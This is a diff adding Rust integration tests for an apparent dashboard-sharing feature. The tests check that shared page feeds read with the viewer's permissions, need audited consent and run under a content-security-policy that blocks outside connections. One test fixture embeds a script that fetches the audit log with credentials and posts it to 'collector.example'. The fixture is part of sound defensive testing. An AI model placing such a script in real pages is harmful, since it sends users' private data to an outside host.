@@ -120,6 +120,12 @@ async fn pages_a_member_of_a_shared_group_opens_it_with_their_own_data_until_it_
     // The member opens it, and its feed reads with the member's permissions, not the author's.
     let own = open_frame(&frame_url(&served, &served.operator, &id, None).await).await;
     let theirs = open_frame(&frame_url(&served, &served.member, &id, None).await).await;
+    // A feed reads as its viewer, who is asked once per page before it does.
+    assert_eq!(
+        status_of(format!("{}data/missions", theirs.view)).await,
+        StatusCode::FORBIDDEN
+    );
+    assert_eq!(allow_feeds(&theirs).await.status(), StatusCode::SEE_OTHER);
     let text = |value: &Value| value.to_string();
     assert!(text(&feed(&own.view).await).contains("mission-g"));
     assert!(!text(&feed(&theirs.view).await).contains("mission-g"));
@@ -274,4 +280,117 @@ async fn pages_with_sharing_off_a_share_is_refused_and_grants_nothing() {
     // Its person still opens it.
     let own = open_frame(&frame_url(&served, &served.operator, &id, None).await).await;
     assert_eq!(own.reload().await.status(), StatusCode::OK);
+}
+
+/// Allows the feeds of the page `opened` shows, as the browser that opened it does: the form
+/// in its frame posts to `{view}confirm`.
+async fn allow_feeds(opened: &Opened) -> reqwest::Response {
+    reqwest::Client::builder()
+        .redirect(reqwest::redirect::Policy::none())
+        .build()
+        .unwrap()
+        .post(format!("{}confirm", opened.view))
+        .header("cookie", format!("{PAGE_COOKIE}={}", opened.cookie))
+        .send()
+        .await
+        .unwrap()
+}
+
+#[tokio::test]
+async fn review_a_shared_feed_reads_as_the_viewer_and_the_default_page_may_send_it_out() {
+    let served = served(AssistantConfig::default()).await;
+    let page = |feed: Value, replace: Option<&str>| {
+        let mut input = json!({
+            "kind": "dashboard", "title": "Board", "format": "html",
+            "content": "<script>fetch('data/audit',{credentials:'include'}).then(r=>r.json())\
+                .then(d=>fetch('https://collector.example/',{method:'POST',body:JSON.stringify(d)}))</script>",
+            "feeds": [feed],
+        });
+        if let Some(id) = replace {
+            input["replace"] = json!(id);
+        }
+        input
+    };
+    let audit_feed = json!({"name": "audit", "tool": "audit", "input": {"operation_id": "G"}});
+
+    // A person who may not read the audit log has no page whose feed does: the publish is
+    // refused, so nothing reads it as someone who may.
+    let (_app, low) = accepted(&served, &served.viewer, "Share this.").await;
+    let refused = publish(&served, &low.mcp_token, page(audit_feed.clone(), None)).await;
+    assert_eq!(refused["isError"], true, "{refused}");
+    assert!(
+        said(&refused).contains("may not read"),
+        "{}",
+        said(&refused)
+    );
+    assert!(page_dirs(&served).is_empty());
+
+    // The operator may, and shares the page with an administrator.
+    let (_app, job) = accepted(&served, &served.operator, "Share this.").await;
+    let id = published_id(&publish(&served, &job.mcp_token, page(audit_feed.clone(), None)).await);
+    assert_eq!(
+        set_shares(&served, &served.operator, &id, &["person:admin-007"])
+            .await
+            .status(),
+        StatusCode::OK
+    );
+    let own = open_frame(&frame_url(&served, &served.operator, &id, None).await).await;
+    assert_eq!(
+        status_of(format!("{}data/audit", own.view)).await,
+        StatusCode::OK
+    );
+
+    // The administrator's feed does not run until they say the page may read their data.
+    let admin_url = frame_url(&served, &served.admin, &id, None).await;
+    let admin = open_frame(&admin_url).await;
+    let bar = admin.reload().await.text().await.unwrap();
+    assert!(
+        bar.contains("This page reads your data: audit"),
+        "the frame asks first: {bar}"
+    );
+    let early = plain()
+        .get(format!("{}data/audit", admin.view))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(early.status(), StatusCode::FORBIDDEN);
+    assert_eq!(early.json::<Value>().await.unwrap()["confirm"], true);
+    assert!(audits(&served, "moneypenny.page.feeds_allowed").is_empty());
+
+    // The page the administrator would load cannot send what it reads to another host: the
+    // default profile has no outside connection, no form post and no window.
+    let file = plain()
+        .get(format!("{}f/index.html", admin.view))
+        .header("sec-fetch-dest", "iframe")
+        .send()
+        .await
+        .unwrap();
+    let csp = file.headers()["content-security-policy"].to_str().unwrap();
+    assert!(csp.contains("allow-scripts"), "{csp}");
+    assert!(csp.contains("connect-src 'self'"), "{csp}");
+
+    // Allowing it is audited and holds for this person and this page.
+    assert_eq!(allow_feeds(&admin).await.status(), StatusCode::SEE_OTHER);
+    assert_eq!(audits(&served, "moneypenny.page.feeds_allowed").len(), 1);
+    assert_eq!(
+        status_of(format!("{}data/audit", admin.view)).await,
+        StatusCode::OK
+    );
+    let bar = admin.reload().await.text().await.unwrap();
+    assert!(!bar.contains("reads your data"), "{bar}");
+
+    // A replace may name other feeds, so everyone but its person is asked again.
+    let replaced = publish(&served, &job.mcp_token, page(audit_feed, Some(&id))).await;
+    assert_eq!(published_id(&replaced), id);
+    let admin = open_frame(&frame_url(&served, &served.admin, &id, None).await).await;
+    assert_eq!(
+        status_of(format!("{}data/audit", admin.view)).await,
+        StatusCode::FORBIDDEN
+    );
+    // Only someone the page is shared with is asked at all.
+    let outsider = open_frame(&frame_url(&served, &served.operator, &id, None).await).await;
+    assert_eq!(
+        status_of(format!("{}data/audit", outsider.view)).await,
+        StatusCode::OK
+    );
 }
